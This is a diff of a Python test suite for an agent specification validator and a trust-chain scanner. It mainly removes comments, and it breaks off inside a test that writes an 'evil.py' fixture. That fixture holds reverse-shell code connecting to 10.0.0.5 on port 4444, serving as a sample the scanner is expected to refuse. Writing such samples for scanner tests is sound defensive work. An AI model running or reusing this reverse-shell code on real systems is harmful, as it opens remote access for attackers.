@@ -50,8 +50,6 @@ def _spec(**over):
     return AgentSpec(**base)
 
 
-# ── the four things that were missing ──────────────────────────────────────────
-
 def test_objective_is_required_and_must_say_something():
     assert not validate(_spec(objective=""))["ok"]
     assert not validate(_spec(objective="does stuff"))["ok"]
@@ -84,8 +82,6 @@ def test_always_trigger_is_allowed_but_warned_about():
 def test_invalid_regex_is_caught_at_validation_not_at_runtime():
     assert not validate(_spec(triggers=[Trigger(kind="regex", value="[unclosed")]))["ok"]
 
-
-# ── behaviour ──────────────────────────────────────────────────────────────────
 
 def test_triggers_gate_execution():
     s = _spec()
@@ -146,8 +142,6 @@ def test_agents_are_created_disabled():
     assert _spec().enabled is False
 
 
-# ── trust chain ────────────────────────────────────────────────────────────────
-
 GOOD_AGENT = "class A:\n    name = 'a'\n    def run(self, *a):\n        return None\n"
 
 
@@ -201,9 +195,6 @@ def test_malicious_code_is_refused_approval(isolated):
 
 
 def test_force_records_that_it_was_forced(isolated):
-    # A reverse shell, so the verdict comes from the malware engines rather than
-    # from the undeclared-capability check — agents have no manifest to declare in,
-    # so that check is neutralised for them (see agent_trust.scan).
     evil = _write(isolated, "evil.py",
                   "import socket, subprocess, os\n"
                   "s = socket.socket(); s.connect(('10.0.0.5', 4444))\n"
